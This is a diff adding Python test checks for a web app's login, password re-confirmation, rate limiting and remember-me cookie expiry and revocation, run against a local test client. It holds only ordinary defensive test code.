+            yield x.path, sorted(x.methods - {"GET", "HEAD"})[0]
+        elif not hasattr(x, "methods"):
+            inner = getattr(x, "original_router", None) or getattr(x, "router", None)
+            yield from ways(getattr(inner, "routes", ()) or ())
+found = {(p, m) for p, m in ways(app.routes) if not p.startswith("/api/")}
+passed = []
+for p, m in sorted(found):
+    if p in OPEN | LOOK:
+        continue
+    at = re.sub(r"\{pc\}", "a" * 64, p)
+    at = re.sub(r"\{\w+\}", "1", at)
+    r = K.request(m, at, data={"csrf": "x"}, follow_redirects=False)
+    if not (r.status_code == 303 and r.headers["location"] == "/password"):
+        passed.append((m, p, r.status_code))
+check(len(found) > 50 and OPEN | LOOK <= {p for p, _ in found} and not passed, f"looking: every way to change something ({len(found)}) asks for the password {passed}")
+check(all(K.post(re.sub(r"\{\w+\}", "1", p), data={"csrf": "x"}, follow_redirects=False).status_code == 403 for p in LOOK),
+      "...what an open page of a PC asks for is let through to its own checks")
+n_tok = lambda: [s.query(EnrollmentToken).count() for s in [SessionLocal()]][0]
+before = n_tok()
+K.get("/start/" + "b" * 64)
+r = K.post("/start/" + "b" * 64, data={"csrf": csrf(K, "/settings?s=me")}, follow_redirects=False)
+check(r.headers["location"] == "/password" and n_tok() == before, "...a PC is not put on the list either, which looks at the session itself")
+
+# the password: from looking to the login of always, back on the page one was on
+K.get("/settings?s=me")
+r = post(K, "/password", "/password", password="wrong-password")
+check(r.headers["location"] == "/password" and "パスワードが違います" in K.get("/password").text and "見るだけの状態です" in K.get("/settings?s=me").text, "a wrong password changes nothing")
+r = post(K, "/password", "/password", password="password-K1")
+page = K.get("/settings?s=me").text
+check(r.headers["location"] == "/settings?s=me" and "変更できるようになりました" in page and "見るだけの状態です" not in page
+      and post(K, "/settings/me", "/settings?s=me", name="Hitori").headers["location"] == "/settings?s=me" and "Hitori" in K.get("/settings?s=me").text,
+      "the password: changes can be made, back on the page one was on")
+check(K.get("/password", follow_redirects=False).status_code == 303 and TestClient(app).get("/password", follow_redirects=False).headers["location"] == "/login",
+      "...who is logged in, or not known at all, is not asked there")
+ratelimit._buckets.clear()
+without_login(K)
+t = csrf(K, "/password")
+codes = [K.post("/password", data={"csrf": t, "password": "no"}, follow_redirects=False) and "試行" in K.get("/password").text for _ in range(12)]
+check(not any(codes[:10]) and all(codes[10:]), "guessing the password is slowed down")
+ratelimit._buckets.clear()
+
+# when it ends
+def copy_of(raw):
+    c = TestClient(app); c.cookies.set(keep.COOKIE, raw); return c
+def opens(c): return c.get("/settings", follow_redirects=False).status_code == 200
+check(opens(copy_of(raw)) and not opens(copy_of(raw + "x")) and not opens(copy_of("")), "only that number opens it")
+with SessionLocal() as s:
+    s.query(Signin).update({Signin.expires_at: utcnow() - dt.timedelta(seconds=1)}); s.commit()
+check(not opens(copy_of(raw)), "...for 30 days from the day it was turned on")
+def on_again():
+    post(K, "/login", "/login", email="keep@solo.test", password="password-K1")
+    post(K, "/settings/keep", "/settings?s=me")
+    return K.cookies.get(keep.COOKIE)
+raw = on_again()
+check(len(kept()) == 1 and opens(copy_of(raw)) and (kept()[0].expires_at - utcnow()).days in (29, 30), "...what is over is not kept")
+r = post(K, f"/settings/keep/{kept()[0].id}/off", "/settings?s=me")
+check(not kept() and not opens(copy_of(raw)), "taken off the list, a copy of the cookie is worth nothing at once")
+raw = on_again()
+post(K, "/logout", "/settings?s=me")
+check(not opens(copy_of(raw)) and not K.cookies.get(keep.COOKIE) and not opens(K), "logging out ends it for that browser")
+raw = on_again()
+check(post(A, f"/settings/keep/{kept()[0].id}/off", "/settings?s=me").status_code == 303 and opens(copy_of(raw)), "nobody takes another person's browser off the list")
+post(K, "/settings/use", "/settings?s=staff", use="org")
+check(not kept() and not opens(copy_of(raw)), "an account that becomes an organization's: every browser ends")
+post(K, "/settings/use", "/settings?s=staff", use="solo")
+check(not opens(copy_of(raw)), "...and does not come back with the way of using")
+raw = on_again()
+with SessionLocal() as s:
+    s.query(User).filter(User.email == "keep@solo.test").update({User.disabled: 1}); s.commit()
+check(not opens(copy_of(raw)), "nor for a person who was switched off")
+with SessionLocal() as s:
+    s.query(User).filter(User.email == "keep@solo.test").update({User.disabled: 0}); s.commit()
+without_login(K)
+post(K, "/login", "/login", email="int@acme.test", password="password-I1")
+check(not K.cookies.get(keep.COOKIE) and not kept(), "somebody else logs in on that browser: it is not kept for the first one")
+
+# after logging in: asked once, and the whole address is where one comes back to
+ratelimit._buckets.clear()
+K2 = TestClient(app)
+K2.get("/settings?s=plan")
+r = post(K2, "/login", "/login", email="keep@solo.test", password="password-K1")
+check(r.headers["location"] == "/settings?s=plan", "logging in leads to the page that was asked for, with what follows its ?")
+check('action="/settings/keep"' in K2.get("/alerts").text and 'action="/settings/keep"' not in K2.get("/alerts").text, "...and one person's own account is asked once whether to open by itself")
+I.get("/lang/ja")
+ratelimit._buckets.clear()
+I4 = TestClient(app)
+post(I4, "/login", "/login", email="int@acme.test", password="password-I1")
+check('action="/settings/keep"' not in I4.get("/alerts").text, "...an organization is not asked")
+I.get("/lang/ko")
 
 if failed:
     raise SystemExit(f"\n{len(failed)} CHECKS FAILED ({ok} passed)")
